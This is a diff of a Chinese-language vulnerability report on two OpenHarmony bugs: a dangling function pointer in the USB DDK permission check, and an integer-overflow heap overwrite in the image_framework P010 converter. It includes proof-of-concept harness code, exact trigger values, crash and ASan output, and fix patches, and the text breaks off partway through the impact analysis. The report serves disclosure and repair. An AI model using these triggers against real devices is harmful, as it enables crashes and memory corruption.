-| 源码文件 | usb/ddk_service/common/src/usb_ddk_permission.cpp |
-| 关键行号 | `InitVerifyAccessToken` 第 36-66 行（L56 赋值、L58-64 失败分支）；`VerifyPermission` 第 87 行调用 |
+| 组件 | drivers/peripheral/usb |
+| 源码文件 | drivers/peripheral/usb/ddk_service/common/src/usb_ddk_permission.cpp:36-66（InitVerifyAccessToken：L56 赋值、L58-64 失败分支缺复位） |
+| 关键行号 | [56, 87] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-672（资源释放后使用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:H/PR:L/UI:N/S:U/C:N/I:L/A:H` = 5.3） |
-| 评级依据 | `dlsym("GetApiVersion")` 失败分支 dlclose 后未复位已赋值的 `g_verifyAccessToken`；VerifyPermission 判空放行后调用悬垂函数指针；触发需 wrapper 库与服务版本错配（AC:H） |
+| CWE 分类 | CWE-672 |
+
+> 源码片段（`drivers/peripheral/usb/ddk_service/common/src/usb_ddk_permission.cpp:36-66（InitVerifyAccessToken：L56 赋值、L58-64 失败分支缺复位）` 关键行号 [56, 87]，摘自案例目录 `source_snippet.txt`）：
 
 ```c
-    g_verifyAccessToken = reinterpret_cast<VerifyAccessTokenFunc>(funcPtr);   // 56
-    void *getApiVersionPtr = dlsym(g_libHandle, "GetApiVersion");             // 58
-    if (getApiVersionPtr == nullptr) {
-        HDF_LOGE(...);
-        dlclose(g_libHandle);              // 61 库已卸载
-        g_libHandle = nullptr;
-        return;                            // 63 g_verifyAccessToken 未复位
+static VerifyAccessTokenFunc g_verifyAccessToken = nullptr;
+static GetApiVersion g_getApiVersion = nullptr;
+static std::mutex g_mutex;
+
+static void InitVerifyAccessToken()
+{
+    if (g_verifyAccessToken != nullptr && g_getApiVersion != nullptr) {
+        return;
     }
-    ...
-    if (g_verifyAccessToken == nullptr) { return false; }        // 82 非空放行
-    uint32_t callerToken = IPCSkeleton::GetCallingTokenID();
-    int result = g_verifyAccessToken(callerToken, permissionName);   // 87 调用已卸载代码段
-```
 
-### 2. 漏洞详细描述
+    g_libHandle = dlopen("libusb_ddk_dynamic_library_wrapper.z.so", RTLD_LAZY);
+    if (g_libHandle == nullptr) {
+        HDF_LOGE("%{public}s dlopen failed: %{public}s", __func__, dlerror());
+        return;
+    }
 
-`InitVerifyAccessToken` 依次 dlsym 两个符号：先 `VerifyAccessToken`（成功即赋给 `g_verifyAccessToken`，L56），再 `GetApiVersion`（L58）。后者失败时 L61-63 依次 `dlclose(g_libHandle)`、`g_libHandle = nullptr`、`return`——**唯独没有复位 `g_verifyAccessToken`**；而 `Reset()`（L68-76）里明明白白有这一句（L71），可见「句柄为空则指针为空」是作者本意的不变量。
+    void *funcPtr = dlsym(g_libHandle, "VerifyAccessToken");
+    if (funcPtr == nullptr) {
+        HDF_LOGE("%{public}s dlsym failed: %{public}s", __func__, dlerror());
+        dlclose(g_libHandle);
+        g_libHandle = nullptr;
+        return;
+    }
 
-返回 `VerifyPermission` 后，L82 的 `if (g_verifyAccessToken == nullptr) return false;` 因指针非空而放行，L87 调用的是已被 `dlclose` 卸载的库中的地址。
+    g_verifyAccessToken = reinterpret_cast<VerifyAccessTokenFunc>(funcPtr);
 
-**版本差异**：v5.1 / v6.0 的早退条件写作 `g_verifyAccessToken != nullptr && g_verifyAccessToken != nullptr`（同指针写两遍的笔误），v7.0 改成 `&& g_getApiVersion != nullptr`——但两者失败分支都没有复位，每次调用都会重新 dlopen/dlclose 并带着悬垂指针返回，缺陷仍在；gitcode master 在失败分支补了 `g_verifyAccessToken = nullptr;` 才是真修复。
-
-**前置条件（如实说明）**：正常同版本构建里 wrapper 同时导出两个符号（`libusb_ddk_dynamic_library_wrapper.map`：`VerifyAccessToken` + `GetApiVersion`），不触发；需要 wrapper 库与服务版本错配（wrapper 较老、不导出 `GetApiVersion`）。故本条按稳健性/安全性缺陷（CWE-672）计 Medium 5.3，不主张任意攻击者可直接触发。触发后落入已卸载代码段 → USB DDK 服务进程崩溃；若地址被后续 dlopen 复用，调用目标不再受控（故 I:L）。
-
-### 3. PoC 源代码
-
-```c
-/* 等价 harness：usb_ddk_permission.cpp L27-102 逐字（gitcode 7.0 141a70d8）*/
-/* 假 wrapper 库 lib_trigger 只导出 VerifyAccessToken；lib_control 两符号都有 */
-bool ok = DdkPermissionManager::VerifyPermission("ohos.permission.USB_MANAGE");
-```
-
-完整驱动见 `cases/usb_ddk_permission_dangling_fnptr/poc.c`（C++ 源），脚本 `tools/harness/repro/usbddk_dangling/build.sh`。
-
-**运行结果（2026-12-16，等价 harness，真实 dlopen/dlclose）**：
-
-```
-trigger: [run] DdkPermissionManager::VerifyPermission("ohos.permission.USB_MANAGE")
-         Segmentation fault (core dumped)    -> trigger_exit=139
-         gdb: #0 0x00007ffff7fb70f9 in ?? ()     （已卸载库地址）
-              #1 OHOS::HDI::Usb::Ddk::DdkPermissionManager::VerifyPermission
-                 at extracted.inc:62（= 源 L87）
-control: [run] returned 1   -> control_exit=0
-```
-
-**层级为「等价 harness」**：四个函数逐字取自 v7.0 文件（L27-102，diff 0 行），`dlopen/dlclose` 为真实 glibc 调用，wrapper 为测试替身（按测例只导出/双导出符号），HDF 日志与 `IPCSkeleton` 为桩。未在设备/服务进程上运行。
-
-### 4. 影响分析
-
-- **影响模块**：`drivers/peripheral/usb` 的 USB Device DDK 服务（`usb_ddk_service_common`）。
-- **影响功能**：`DdkPermissionManager::VerifyPermission`（usb_service / scsi_service 等调用点）；`GetHapApiVersion` 因 `g_getApiVersion` 为空会安全失败。
-- **影响版本**：v5.1 / v6.0 / v7.0 在位；gitcode master（d2c6600）已修复；v4.1 / v5.0 的 `usb/ddk_service/common` 为空目录、文件未引入 → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.3）。对已卸载代码段的间接调用（SIGSEGV）或地址复用后的失控调用；需版本错配。
-
-### 5. 修复建议
-
-```c
+    void *getApiVersionPtr = dlsym(g_libHandle, "GetApiVersion");
     if (getApiVersionPtr == nullptr) {
         HDF_LOGE("%{public}s dlsym getApiVersionPtr failed: %{public}s", __func__, dlerror());
         dlclose(g_libHandle);
         g_libHandle = nullptr;
-        g_verifyAccessToken = nullptr;      /* 补上这一句 */
+        g_verifyAccessToken = nullptr;
         return;
     }
+    g_getApiVersion = reinterpret_cast<GetApiVersion>(getApiVersionPtr);
+}
+
+void DdkPermissionManager::Reset()
+{
+
 ```
 
-恢复不变量「`g_libHandle == nullptr` 时两个函数指针都为 `nullptr`」。补丁基线为 v7.0 文件；见 `cases/usb_ddk_permission_dangling_fnptr/patch.diff`（镜像 `patches/usb_ddk_permission_dangling_fnptr.patch`）。
+### 2. 漏洞详细描述
+
+InitVerifyAccessToken 先 L56 把 dlsym 结果赋给 g_verifyAccessToken，再 L58 dlsym("GetApiVersion")；失败分支 L61-63 dlclose + g_libHandle=nullptr + return，唯独没有把 g_verifyAccessToken 复位（Reset() 里 L71 有这一句）。返回后 VerifyPermission L82 判空放行，L87 调用 g_verifyAccessToken → 已卸载代码段的悬垂函数指针。v7.0 的早退条件已改成 && g_getApiVersion != nullptr，但每次重试都会重新 dlopen/dlclose 并带着悬垂指针返回，缺陷仍在。
+
+**触发条件**：libusb_ddk_dynamic_library_wrapper.z.so 导出 VerifyAccessToken 但不导出 GetApiVersion（wrapper 与服务版本错配）：InitVerifyAccessToken 赋值 g_verifyAccessToken 后 dlsym(GetApiVersion) 失败，dlclose 卸载库且只清 g_libHandle；VerifyPermission 判空为非空后调用该指针，落入已卸载的代码段。
+
+**影响路径**：USB DDK 服务（usb_service/scsi_service 等）的权限检查 → DdkPermissionManager::VerifyPermission(permissionName) → InitVerifyAccessToken → L87 g_verifyAccessToken(callerToken, permissionName)
+
+### 3. PoC 源代码
+
+```c
+/* Reproduction driver for usb_ddk_permission dangling function pointer (CWE-672).
+ *
+ * Case: usb_ddk_permission_dangling_fnptr
+ * Defect: drivers/peripheral/usb/ddk_service/common/src/usb_ddk_permission.cpp
+ *   v7.0 141a70d8: L56 assigns g_verifyAccessToken; L58-64 dlsym("GetApiVersion")
+ *   fails -> dlclose(g_libHandle); g_libHandle = nullptr; return;  (g_verifyAccessToken
+ *   is NOT reset) -> VerifyPermission L87 calls the stale pointer.
+ *   v5.1/v6.0 have the same failure branch (their early check is the typo
+ *   `g_verifyAccessToken != nullptr && g_verifyAccessToken != nullptr`).
+ *   gitcode master d2c6600 adds `g_verifyAccessToken = nullptr;` (fixed).
+ *
+ * This is a C++ source (namespace + std::string); build.sh compiles it with c++.
+ * Same as tools/harness/repro/usbddk_dangling/harness.cpp; the wrapper library
+ * is a test double built by build.sh (trigger: VerifyAccessToken only).
+ */
+/* Reproduction driver for usb_ddk_permission dangling function pointer (CWE-672).
+ *
+ * Case: usb_ddk_permission_dangling_fnptr
+ * Defect: drivers/peripheral/usb/ddk_service/common/src/usb_ddk_permission.cpp
+ *   L56  g_verifyAccessToken = reinterpret_cast<VerifyAccessTokenFunc>(funcPtr);
+ *   L58  void *getApiVersionPtr = dlsym(g_libHandle, "GetApiVersion");
+ *   L59  if (getApiVersionPtr == nullptr) {
+ *   L61      dlclose(g_libHandle);          // library unloaded
+ *   L62      g_libHandle = nullptr;
+ *   L63      return;                        // g_verifyAccessToken NOT reset (v7.0, v6.0, v5.1)
+ *   L87  int result = g_verifyAccessToken(callerToken, permissionName);  // jump into unmapped code
+ *
+ * The extracted functions are from gitcode OpenHarmony-7.0-Release 141a70d8
+ * (affected). gitcode master d2c6600 adds `g_verifyAccessToken = nullptr;` in
+ * the failure branch (fixed).
+ *
+ * The wrapper library libusb_ddk_dynamic_library_wrapper.z.so is supplied as a
+ * test double by build.sh:
+ *   lib_trigger/ : exports VerifyAccessToken only  -> dlsym(GetApiVersion) fails
+ *   lib_control/ : exports both symbols            -> init succeeds
+ */
+#include "shim.h"
+
+uint32_t IPCSkeleton::GetCallingTokenID()
+{
+    return 1;
+}
+
+namespace OHOS {
+namespace HDI {
+namespace Usb {
+namespace Ddk {
+#include "extracted.inc"
+} // namespace Ddk
+} // namespace Usb
+} // namespace HDI
+} // namespace OHOS
+
+int main(void)
+{
+    printf("[run] DdkPermissionManager::VerifyPermission(\"ohos.permission.USB_MANAGE\")\n");
+    fflush(stdout);
+    bool ok = OHOS::HDI::Usb::Ddk::DdkPermissionManager::VerifyPermission("ohos.permission.USB_MANAGE");
+    printf("[run] returned %d\n", (int)ok);
+    return 0;
+}
+
+```
+
+**PoC 使用方法**：
+['bash tools/harness/repro/usbddk_dangling/build.sh          # trigger -> SIGSEGV, exit 139', 'bash tools/harness/repro/usbddk_dangling/build.sh control  # returned 1, exit 0']
+
+### 4. 影响分析
+
+**影响的代码模块**：drivers/peripheral/usb
+
+**影响的功能模块**：drivers/peripheral/usb · ddk_service/common/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: ✅ fixed（分支实证：该分支基线已含修复）
+
+（本案例 6 分支：affected 3 = 符号探测 3；not_affected 2；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
+
+### 5. 修复建议
+
+在 getApiVersionPtr == nullptr 分支补 g_verifyAccessToken = nullptr;（或把 g_verifyAccessToken 的赋值推迟到两个 dlsym 都成功之后），恢复不变量：g_libHandle == nullptr 时两个函数指针都为 nullptr。gitcode master d2c6600 已按此修复。见 cases/usb_ddk_permission_dangling_fnptr/patch.diff（镜像 patches/usb_ddk_permission_dangling_fnptr.patch，基线为 v7.0 文件）。
+
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/drivers/peripheral/usb/ddk_service/common/src/usb_ddk_permission.cpp
++++ b/drivers/peripheral/usb/ddk_service/common/src/usb_ddk_permission.cpp
+@@ -60,6 +60,7 @@
+         HDF_LOGE("%{public}s dlsym getApiVersionPtr failed: %{public}s", __func__, dlerror());
+         dlclose(g_libHandle);
+         g_libHandle = nullptr;
++        g_verifyAccessToken = nullptr;
+         return;
+     }
+     g_getApiVersion = reinterpret_cast<GetApiVersion>(getApiVersionPtr);
+
+```
+
+---
 
 ## image-framework-p010-budget-wrap
 
@@ -5852,114 +8768,281 @@ control: [run] returned 1   -> control_exit=0
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/multimedia/image_framework（图像格式转换库） |
-| 源码文件 | frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp |
-| 关键行号 | `YuvP010ToYuv` 第 753-803 行（L770-771 预算、L777 分配、L782 调用）；`NV12P010ToNV21P010SoftDecode` 第 159-174 行；`YuvP010ToRGB10` 第 301-340 行（同形） |
-| CVE 编号 | （新发现；快照缺失的上游安全加固） |
-| CWE 分类 | CWE-190（整数溢出）→ CWE-787（越界写） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:H/PR:L/UI:N/S:U/C:N/I:L/A:H` = 5.3） |
-| 评级依据 | 中间缓冲大小按 `(size_t(uvOffset) + size_t(uvStride)*uvHeight)*2` 计算，32 位元数据字段的乘积在 size_t 内回绕为 2 字节，`new[]` 后 swap helper 按 `uvOffset` 写 `uint16_t` 越界；触发需特定 YUVDataInfo 几何（AC:H） |
+| 组件 | foundation/multimedia/image_framework |
+| 源码文件 | foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp:753-803（YuvP010ToYuv：L769 分支、L770-771 预算、L772 检查、L777 分配、L782 调用） |
+| 关键行号 | [159, 803] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-190, CWE-787 |
 
-```cpp
-    if (srcParam.format == PixelFormat::YCRCB_P010) {
-        size_t midBufferSize = (static_cast<size_t>(yDInfo.uvOffset) +      // 770
-            static_cast<size_t>(yDInfo.uvStride) * yDInfo.uvHeight) * TWO_SLICES;  // 771
-        if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) { // 772
-            ...
-        }
-        midBuffer = new(std::nothrow) uint8_t[midBufferSize]();             // 777
-        ...
-        NV12P010ToNV21P010SoftDecode(srcParam.slice[0], yDInfo, midBuffer); // 782
-```
-```cpp
-    uint32_t size_uv = yDInfo.uvOffset / TWO_SLICES;                        // 165
-    for (uint32_t i = 0; i < yDInfo.uvOffset; i++) {                        // 166
-        dst[i] = src[i];                                                    // 167  uint16_t 写
+> 源码片段（`foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp:753-803（YuvP010ToYuv：L769 分支、L770-771 预算、L772 检查、L777 分配、L782 调用）` 关键行号 [159, 803]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    destParam.format = dstFormat;
+    if (!YuvP010ToYuvParam(yDInfo, srcParam, destParam, destInfo)) {
+        IMAGE_LOGE("yuv conversion to yuv failed!");
+        return false;
     }
+    if (srcParam.format == PixelFormat::YCRCB_P010) {
+        size_t midBufferSize = static_cast<size_t>((yDInfo.uvOffset + yDInfo.uvStride * yDInfo.uvHeight) * TWO_SLICES);
+        if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) {
+            IMAGE_LOGE("Invalid destination buffer size is 0!");
+            return false;
+        }
+        uint8_t *midBuffer = nullptr;
+        midBuffer = new(std::nothrow) uint8_t[midBufferSize]();
+        if (midBuffer == nullptr) {
+            IMAGE_LOGE("Apply space for dest buffer failed!");
+            return false;
+        }
+        NV12P010ToNV21P010SoftDecode(srcParam.slice[0], yDInfo, midBuffer);
+        SrcConvertParam midParam = {yDInfo.yWidth, yDInfo.yHeight};
+        midParam.format = srcFormat;
+        midParam.buffer = midBuffer;
+        midParam.slice[0] = midParam.buffer + yDInfo.yOffset;
+        midParam.slice[1] = midParam.buffer + yDInfo.uvOffset * TWO_SLICES;
+        midParam.stride[0] = static_cast<int>(yDInfo.yStride) * TWO_SLICES;
+        midParam.stride[1] = static_cast<int>(yDInfo.uvStride) * TWO_SLICES;
+        if (!SoftDecode(midParam, destParam)) {
+            IMAGE_LOGE("yuv manual conversion to yuv failed!");
+            delete[] midBuffer;
+            return false;
+        }
+        delete[] midBuffer;
+        return true;
+    }
+    if (!SoftDecode(srcParam, destParam)) {
+        IMAGE_LOGE("yuv manual conversion to yuv failed!");
+        return false;
+    }
+    return true;
+}
+
+static bool YuvP010ToYuvP010Param(const YUVDataInfo &yDInfo, SrcConvertParam &srcParam, DestConvertParam &destParam,
+                                  DestConvertInfo &destInfo)
+{
+    srcParam.slice[0] = srcParam.buffer + yDInfo.yOffset;
+    srcParam.slice[1] = srcParam.buffer + yDInfo.uvOffset * TWO_SLICES;
+
+    srcParam.stride[0] = static_cast<int>(yDInfo.yStride) * TWO_SLICES;
+    srcParam.stride[1] = static_cast<int>(yDInfo.uvStride) * TWO_SLICES;
+
+    uint32_t dstyStride = 0;
+    uint32_t dstuvStride = 0;
+    if (destInfo.allocType == AllocatorType::DMA_ALLOC) {
+        dstyStride = destInfo.yStride;
+        dstuvStride = destInfo.uvStride;
+        destParam.slice[0] = destInfo.buffer + destInfo.yOffset;
+        destParam.slice[1] = destInfo.buffer + destInfo.uvOffset * TWO_SLICES;
+    } else {
+        dstyStride = destParam.width;
+        dstuvStride = (destParam.width % EVEN_ODD_DIVISOR == 0) ?
+
 ```
 
 ### 2. 漏洞详细描述
 
-`YuvP010ToYuv` 处理 `YCRCB_P010 → NV12` 时，先把源平面做 NV12/NV21 交换到一块临时堆缓冲：大小按 `L770-771` 用 `uvOffset + uvStride * uvHeight`（再乘 2）计算。`uvStride / uvHeight / uvOffset` 都是 `YUVDataInfo` 的 uint32 字段（来自 `PixelMap::GetImageYUVInfo`，可由解码插件的 `PlImageInfo` 或 `SetImageYUVInfo` 填入）。在 64 位 size_t 下取上游回归用例的几何：`uvStride=0x80000001`、`uvHeight=0xFFFFFFFE`、`uvOffset=3`：
+YuvP010ToYuv 在 srcParam.format == YCRCB_P010 分支用 (static_cast<size_t>(yDInfo.uvOffset) + static_cast<size_t>(yDInfo.uvStride) * yDInfo.uvHeight) * TWO_SLICES 计算中间缓冲区大小（L770-771）。uvStride、uvHeight、uvOffset 均为 uint32 元数据字段：当 uvStride=0x80000001、uvHeight=0xFFFFFFFE、uvOffset=3 时，64 位无符号乘积与乘 2 回绕为 2（3 + (2^31+1)(2^32-2) = 2^63+1，×2 = 2^64+2 ≡ 2），midBufferSize=2 因而不满足 ==0 或 >600MB 的检查；L777 new(std::nothrow) uint8_t[2]() 成功分配 2 字节；L782 调用 NV12P010ToNV21P010SoftDecode，其 L166-168 第一循环 for (i=0; i<uvOffset(3); ++i) dst[i]=src[i] 以 uint16_t 写 dst[0..2]，在 i=1 即写出 2 字节堆块（WRITE of size 2）。L172-173 第二循环还会按 dst_vu=dst+uvOffset 再越界写。YuvP010ToRGB10（L318-330）使用完全相同的预算表达式与调用。上游修复 abcf51c4 增加 CheckP010IntermediateBudget（但初版仍用 size_t 乘法），dbbfec05 改为 uint64 样本数比较并另加 uvSamples 一致性守卫后才闭合。
 
-- `3 + (2^31+1)(2^32-2) = 2^63 + 1`；再乘 `TWO_SLICES=2` 得 `2^64 + 2`，按无符号回绕为 **2**；
-- `midBufferSize=2` 通过了 L772 的 `==0` 与 `> 600MB` 检查；
-- L777 分配 2 字节堆块后，L782 调用 `NV12P010ToNV21P010SoftDecode`：L166-168 第一循环按 `uvOffset=3` 以 `uint16_t` 写 `dst[0..2]`（6 字节），在 `i=1`（偏移 2..3）就越过 2 字节堆块；L169-172 第二循环还会用 `dst_vu = dst + uvOffset` 再写更远。
+**触发条件**：源格式 YCRCB_P010、目标 NV12（NV21 同路径）；YUVDataInfo{yWidth=2, yHeight=2, yStride=2, uvWidth=1, uvStride=UINT32_MAX/2+2 (0x80000001), uvHeight=UINT32_MAX-1 (0xFFFFFFFE), uvOffset=3}；srcBuffer 至少 6 字节有效（PoC 用 64 字节）使源读取不先崩；预算回绕为 2 字节后，NV12P010ToNV21P010SoftDecode 在 dst[1]（偏移 2..3）越界写。对照几何 uvStride=2,uvHeight=1,uvOffset=4 得到 midBufferSize=12，正常返回。
 
-`YuvP010ToRGB10`（L301-340）在 `YCRCB_P010` 分支使用同一预算表达式（L318-319）与同一 helper 调用（L330），缺陷相同。
-
-**前置条件（如实说明）**：需要 `YUVDataInfo` 给出极端平面几何（正常解码的 stride/height 由宽高算出，罕见此组合）；本机未追到跨进程或文件解析端到端入口，也不主张任意攻击者可直接触发。按 CWE-190→CWE-787 的 API/元数据信任边界缺陷计 Medium 5.3：触发后为确定的堆越界写（ASan 实测），可致调用进程崩溃或堆破坏。
-
-**与上游时间线**：本地检出快照为 2026-12-10 01:22；上游 image_framework 在 2026-12-10 18:38（abcf51c4，增加 `CheckP010IntermediateBudget`）与 19:11（dbbfec05，把预算比较改为 uint64 样本数防回绕）合入修复，gitcode master 08b939bc 已含完整守卫。本地检出因此仍是修复前代码。
+**影响路径**：ImageFormatConvertUtils::NV21P010ToNV12 / NV21P010ToNV21（映射表 image_format_convert.cpp:164）→ YuvP010ToYuv（L753）→ L770-771 计算 midBufferSize → L777 new uint8_t[] → L782 NV12P010ToNV21P010SoftDecode（RGB 目标走 YuvP010ToRGB10 L301-330，同形）
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 harness：image_format_convert_utils.cpp L159-174 / L724-751 / L753-803 逐字 */
-YUVDataInfo info; info.yWidth=2; info.yHeight=2; info.yStride=2; info.uvWidth=1;
-info.uvStride = (UINT32_MAX / 2) + 2;   /* 0x80000001 */
-info.uvHeight = UINT32_MAX - 1;         /* 0xFFFFFFFE */
-info.uvOffset = 3;
-YuvP010ToYuv(src, info, PixelFormat::YCRCB_P010, dest /*NV12*/, PixelFormat::NV12);
+/* Reproduction driver for the image_framework P010 intermediate-buffer budget wrap
+ * (CWE-190 -> CWE-787, heap-buffer-overflow write).
+ *
+ * Case: image_framework_p010_budget_wrap
+ * Defect: foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/
+ *   image_format_convert_utils.cpp (本地 2026-12-10 01:22 检出，修复前)
+ *   L770-771: midBufferSize = (size_t(uvOffset) + size_t(uvStride) * uvHeight) * TWO_SLICES;
+ *             with uvStride=0x80000001, uvHeight=0xFFFFFFFE, uvOffset=3 the 64-bit product
+ *             wraps to 3 + (2^31+1)(2^32-2) = 2^63+1, times 2 -> 2 (mod 2^64).
+ *   L772:     == 0 / > 600MB check passes because midBufferSize == 2.
+ *   L777:     new(std::nothrow) uint8_t[midBufferSize]() allocates a 2-byte heap block.
+ *   L782 -> L166-168: NV12P010ToNV21P010SoftDecode writes dst[i] = src[i] for i < uvOffset
+ *             (= 3) as uint16_t -> dst[1] at offset 2..3 overflows the 2-byte block.
+ *   L318-330: YuvP010ToRGB10 has the same budget expression and swap call.
+ *
+ * Upstream fix: abcf51c4 (2026-12-10 18:38) + dbbfec05 (2026-12-10 19:11), present in
+ * gitcode master 08b939bc (CheckP010IntermediateBudget + uvSamples guard).
+ *
+ * Build: bash tools/harness/repro/image_p010/build.sh [control]
+ */
+#include "shim.h"
+
+#include <cstring>
+
+namespace OHOS {
+namespace Media {
+
+/* SoftDecode (ffmpeg/libyuv backend) stand-in: the trigger aborts in the swap helper
+ * before reaching it; the control path only checks that the function returns true. */
+static bool SoftDecode(const SrcConvertParam &, const DestConvertParam &)
+{
+    return true;
+}
+
+#include "extracted.inc"
+
+}  // namespace Media
+}  // namespace OHOS
+
+using namespace OHOS::Media;
+
+static int run_case(bool control)
+{
+    alignas(16) uint8_t src[64];
+    alignas(16) uint8_t dstBuf[64];
+    (void)memset(src, 0x11, sizeof(src));
+    (void)memset(dstBuf, 0, sizeof(dstBuf));
+
+    YUVDataInfo info;
+    info.imageSize = {2, 2};
+    info.yWidth = 2;
+    info.yHeight = 2;
+    info.yStride = 2;
+    info.uvWidth = 1;
+    if (control) {
+        info.uvStride = 2;
+        info.uvHeight = 1;
+        info.uvOffset = 4;
+    } else {
+        info.uvStride = (UINT32_MAX / 2) + 2;  /* 0x80000001 */
+        info.uvHeight = UINT32_MAX - 1;        /* 0xFFFFFFFE */
+        info.uvOffset = 3;                     /* 0x00000003 */
+    }
+
+    DestConvertInfo dest;
+    dest.width = 2;
+    dest.height = 2;
+    dest.format = PixelFormat::NV12;
+    dest.allocType = AllocatorType::SHARE_MEM_ALLOC;
+    dest.buffer = dstBuf;
+    dest.bufferSize = sizeof(dstBuf);
+
+    const size_t wrapped =
+        (static_cast<size_t>(info.uvOffset) + static_cast<size_t>(info.uvStride) * info.uvHeight) * TWO_SLICES;
+    fprintf(stderr,
+        "[run] %s uvStride=0x%08X uvHeight=0x%08X uvOffset=%u -> midBufferSize=%zu\n",
+        control ? "control" : "trigger", info.uvStride, info.uvHeight, info.uvOffset, wrapped);
+    fflush(stderr);
+
+    bool ok = YuvP010ToYuv(src, info, PixelFormat::YCRCB_P010, dest, PixelFormat::NV12);
+    fprintf(stderr, "[run] YuvP010ToYuv returned %s\n", ok ? "true" : "false");
+    fflush(stderr);
+    return ok ? 0 : 1;
+}
+
+int main(int argc, char **argv)
+{
+    const bool control = (argc > 1 && strcmp(argv[1], "control") == 0);
+    return run_case(control);
+}
+
 ```
 
-完整驱动见 `cases/image_framework_p010_budget_wrap/poc.c`（C++ 源）；脚本 `tools/harness/repro/image_p010/build.sh`。
-
-**运行结果（2026-12-16，等价 ASan harness）**：
-
-```
-trigger: [run] trigger uvStride=0x80000001 uvHeight=0xFFFFFFFE uvOffset=3 -> midBufferSize=2
-         ==644==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x502000000012
-         WRITE of size 2 at 0x502000000012 thread T0
-           #0 NV12P010ToNV21P010SoftDecode extracted.inc:17（= 源 L167）
-           #1 YuvP010ToYuv extracted.inc:84（= 源 L782）
-         0x502000000012 is located 0 bytes after 2-byte region [0x502000000010,0x502000000012)
-         trigger_exit=1
-control: [run] control uvStride=0x00000002 uvHeight=0x00000001 uvOffset=4 -> midBufferSize=12
-         [run] YuvP010ToYuv returned true
-         control_exit=0
-```
-
-**等价 harness（保留作逐字节对照）**：三个函数逐字取自本地修复前文件；shim 仅提供 `YUVDataInfo`/`DestConvertInfo` 等类型与常量，`SoftDecode`（ffmpeg/libyuv 后端）为桩（触发路径在到达它之前即越界，对照路径返回 true）。
-
-**真库复验（2026-12-16，真库 libimage_native.z.so）**：直接 dlopen 树内 x86_64_virt 产出的 `libimage_native.z.so`，调用其导出符号 `OHOS::Media::ImageFormatConvertUtils::NV21P010ToNV12@@1.0`（客户端 `poc_real.c`，脚本 `tools/harness/repro/image_p010_real/run.sh`）：
-
-```
-trigger: [run] trigger real libimage_native NV21P010ToNV12 uvStride=0x80000001 uvHeight=0xFFFFFFFE uvOffset=3 -> budget=2
-         SIGSEGV（run_exit=139）；gdb #0 __libc_free+150，栈返回地址落 libimage_native.z.so file offset 0xbcb59
-         llvm-addr2line(lib.unstripped)：OHOS::Media::YuvP010ToYuv（image_format_convert_utils.cpp）
-control: [run] control ... uvStride=0x00000002 uvHeight=0x00000001 uvOffset=4 -> budget=12
-         [run] NV21P010ToNV12 returned true，control_exit=0
-```
-
-即同一几何下真库分配 2 字节 `midBuffer`，交换循环写坏堆后由 `delete[]` 触发 `__libc_free` 崩溃；ASan 等价 harness 精确指出越界写为 `WRITE of size 2`。证据：`tools/harness/repro/image_p010_real/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/image_p010/build.sh          # 等价 ASan trigger -> heap-buffer-overflow, exit 1', 'bash tools/harness/repro/image_p010/build.sh control  # 等价 control returned true, exit 0', 'bash tools/harness/repro/image_p010_real/run.sh       # 真库 trigger -> SIGSEGV (__libc_free), exit 139; control -> true, exit 0', 'bash tools/harness/repro/image_p010_real/run_gdb.sh   # 真库 gdb：__libc_free，返回地址 libimage_native 0xbcb59 = YuvP010ToYuv']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/multimedia/image_framework` 的格式转换库（`libimage_native` 等）。
-- **影响功能**：`ImageFormatConvertUtils::NV21P010ToNV12 / NV21P010ToNV21 / NV21P010ToRGB*` 等 YCRCB_P010 输出转换；调用入口 `ImageFormatConvert::YUVConvertImageFormatOption`（从 PixelMap 取 `GetImageYUVInfo` 后调度到该函数）。
-- **影响版本**：v5.0 / v5.1 / v6.0 / v7.0 均含无预算守卫的回绕表达式（v5.0/5.1 为 `(uvOffset + uvWidth*uvWidth*2)*2`，v6.0 为 `(uvOffset + uvWidth*uvHeight*2)*2`，v7.0 为 `(uvOffset + uvStride*uvHeight)*2`，均为 uint32 乘法）；v4.1 的 converter 目录无 `image_format_convert_utils.cpp`，未引入；gitcode master（08b939bc）已修复。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.3）。确定的堆越界写（2 字节块上写 6+ 字节，且第二循环继续外写）；利用前提为极端 `YUVDataInfo` 几何。
+**影响的代码模块**：foundation/multimedia/image_framework
+
+**影响的功能模块**：foundation/multimedia/image_framework · frameworks/innerkitsimpl/converter/src
+
+**影响的 OpenHarmony 版本分支**：
+
